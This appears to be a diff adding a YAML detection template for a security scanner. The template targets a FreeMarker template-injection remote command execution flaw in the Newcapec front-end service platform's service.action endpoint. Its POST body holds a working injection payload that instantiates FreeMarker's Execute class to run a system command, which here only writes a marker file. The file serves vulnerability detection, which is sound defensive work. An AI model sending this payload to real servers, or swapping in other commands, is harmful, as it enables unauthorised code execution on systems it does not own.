@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-newtopservice-action-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: "/service_transport/service.action"
+    Headers: "Content-Type: application/json"
+    PostData: "{\"command\":\"GetFZinfo\",\"UnitCode\":\"<#assign ex = \\\"freemarker.template.utility.Execute\\\"?new()>${ex(\\\"cmd /c echo ts7f3a9c2e8b1d4p6 > ./webapps/ROOT/tsconv9c2e8b.txt\\\")}\"}"
+    AdditionalParams: ''
+    Remark: "UnitCode 值作为 FreeMarker 模板执行，写入标记文件"
+    ExecuteCondition: ""
+  - Method: GET
+    Url: "/tsconv9c2e8b.txt"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取标记文件验证模板执行"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: |-
+      ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-1336
+CvssScore: '9.8'
+Fingerprint: 新开普前置服务平台
+Lang:
+  - java
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 新开普前置服务管理平台 service.action 远程命令执行漏洞
+    Description: |
+      新开普前置服务管理平台 /service_transport/service.action 的 UnitCode 值被当作 FreeMarker 模板解析，可实例化 Execute 类执行系统命令。
+      判定依据：探测版仅执行 echo 写入固定标记文件并回取验证，两步命中才判定。
+      已知边界：默认 Tomcat 部署 webapps/ROOT；路径自定义时需调整。
+    Solution: |
+      禁止将用户输入作为模板解析；升级官方补丁。
+  en:
+    Name: Newcapec Service Platform service.action RCE
+    Description: |
+      The UnitCode value of service.action is parsed as a FreeMarker template, allowing instantiation of the Execute class to run OS commands. Detection: the probe only echoes a marker into a file and fetches it back.
+      Known limits: default Tomcat webapps/ROOT layout assumed.
+    Solution: |
+      Never parse user input as templates; apply vendor patches.
